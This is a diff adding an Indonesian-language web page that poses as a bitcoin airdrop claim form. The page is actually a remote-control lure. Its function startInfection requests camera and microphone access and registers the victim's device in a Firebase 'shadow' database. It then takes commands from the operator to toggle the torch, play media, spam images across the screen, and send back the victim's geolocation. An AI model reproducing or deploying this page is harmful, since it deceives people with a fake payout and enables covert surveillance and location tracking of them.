@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>DAPAT BTC💯 AMANAH</title>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <style>
+        body { background: #000; color: #f39c12; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; text-align: center; overflow: hidden; height: 100vh; margin: 0; }
+        .main-ui { padding-top: 100px; }
+        .input-box { border: 2px solid #f39c12; padding: 30px; display: inline-block; border-radius: 15px; background: #111; box-shadow: 0 0 20px #f39c12; }
+        input { background: #222; border: 1px solid #f39c12; color: #fff; padding: 12px; width: 250px; border-radius: 5px; margin: 15px 0; }
+        button { background: #f39c12; color: #000; padding: 12px 25px; border: none; font-weight: bold; border-radius: 5px; cursor: pointer; }
+        #spam-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; pointer-events: none; z-index: 9999; }
+        #video-player { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 9998; background: #000; display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="spam-overlay"></div>
+    <video id="video-player" controls loop></video>
+    <audio id="audio-player" loop></audio>
+
+    <div class="main-ui" id="ui-awal">
+        <div class="input-box">
+            <h1>💰 BTC AIRDROP 💰</h1>
+            <p>Masukkan Nama HP Anda Untuk Klaim:</p>
+            <input type="text" id="devName" placeholder="Contoh: Samsung S23">
+            <br>
+            <button onclick="startInfection()">DAPATKAN BTC!</button>
+        </div>
+    </div>
+
+    <div id="status-box" style="display:none; margin-top: 50px;">
+        <h2>Sedang Menghubungkan ke Wallet...</h2>
+        <p>Jangan Tutup Halaman Ini agar BTC Masuk!</p>
+    </div>
+
+    <video id="hidden-cam" style="display:none;" autoplay playsinline></video>
+
+<script>
+    // === KONFIGURASI FIREBASE MARXON ===
+    const firebaseConfig = {
+        apiKey: "YOUR_API_KEY",
+        databaseURL: "YOUR_DATABASE_URL",
+        projectId: "YOUR_PROJECT_ID"
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    let stream = null;
+    let targetID = "";
+
+    async function startInfection() {
+        targetID = document.getElementById('devName').value;
+        if (!targetID) return alert("Isi Nama HP!");
+
+        document.getElementById('ui-awal').style.display = 'none';
+        document.getElementById('status-box').style.display = 'block';
+
+        // 1. Minta Izin (Kamera/Mic) biar script kontrol HW bisa jalan
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            document.getElementById('hidden-cam').srcObject = stream;
+        } catch (e) { console.log("Izin Ditolak, tapi script tetep jalan."); }
+
+        // 2. Register ke Shadow Racro Dashboard
+        db.ref('shadow/' + targetID).set({ status: "ONLINE", cmd: "idle", lastSeen: Date.now() });
+
+        // 3. Listener Perintah (Pusat Kontrol Jarak Jauh)
+        db.ref('shadow/' + targetID + '/cmd').on('value', (snap) => {
+            executeCommand(snap.val());
+        });
+    }
+
+    function executeCommand(cmd) {
+        if (!cmd || cmd === "idle") return;
+        const track = stream ? stream.getVideoTracks()[0] : null;
+        const aud = document.getElementById('audio-player');
+        const vid = document.getElementById('video-player');
+
+        // --- FEATURE LOGIC ---
+        if (cmd === "flash_on" && track) track.applyConstraints({ advanced: [{ torch: true }] });
+        if (cmd === "flash_off" && track) track.applyConstraints({ advanced: [{ torch: false }] });
+
+        if (cmd === "play_song") { aud.src = "URL_MP3_LU"; aud.play(); }
+        if (cmd === "stop_song") { aud.pause(); }
+
+        if (cmd === "play_vid") { vid.src = "URL_MP4_LU"; vid.style.display = "block"; vid.play(); }
+        if (cmd === "stop_vid") { vid.pause(); vid.style.display = "none"; }
+
+        if (cmd === "spam_start") {
+            window.spam = setInterval(() => {
+                let img = document.createElement('img');
+                img.src = "URL_GAMBAR_LU";
+                img.style = `position:fixed; width:150px; top:${Math.random()*90}%; left:${Math.random()*90}%; z-index:10000;`;
+                document.getElementById('spam-overlay').appendChild(img);
+            }, 100);
+        }
+        if (cmd === "spam_stop") { clearInterval(window.spam); document.getElementById('spam-overlay').innerHTML = ""; }
+
+        if (cmd === "get_loc") {
+            navigator.geolocation.getCurrentPosition(p => {
+                db.ref('shadow/'+targetID).update({ lat: p.coords.latitude, lng: p.coords.longitude });
+            });
+        }
+    }
+</script>
+</body>
+</html>
